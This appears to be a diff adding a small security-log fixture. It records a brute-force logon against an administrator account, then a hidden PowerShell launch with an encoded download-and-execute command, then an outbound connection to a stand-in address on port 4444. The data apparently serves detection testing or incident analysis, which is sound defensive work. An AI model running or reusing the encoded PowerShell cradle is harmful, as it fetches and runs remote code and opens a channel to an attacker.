@@ -1,0 +1,6 @@
+{"timestamp": "2026-11-28T10:14:01Z", "host": "FIN-WS-04", "event_id": 4625, "user": "administrator", "src_ip": "192.168.56.77", "message": "An account failed to log on"}
+{"timestamp": "2026-11-28T10:14:05Z", "host": "FIN-WS-04", "event_id": 4625, "user": "administrator", "src_ip": "192.168.56.77", "message": "An account failed to log on"}
+{"timestamp": "2026-11-28T10:14:10Z", "host": "FIN-WS-04", "event_id": 4625, "user": "administrator", "src_ip": "192.168.56.77", "message": "An account failed to log on"}
+{"timestamp": "2026-11-28T10:14:18Z", "host": "FIN-WS-04", "event_id": 4624, "user": "administrator", "src_ip": "192.168.56.77", "message": "An account was successfully logged on"}
+{"timestamp": "2026-11-28T10:14:25Z", "host": "FIN-WS-04", "event_id": 1, "user": "administrator", "src_ip": "192.168.56.77", "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "command_line": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"}
+{"timestamp": "2026-11-28T10:14:32Z", "host": "FIN-WS-04", "event_id": 3, "user": "administrator", "src_ip": "192.168.56.77", "dest_ip": "203.0.113.99", "dest_port": 4444, "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "message": "Sysmon NetworkConnect"}
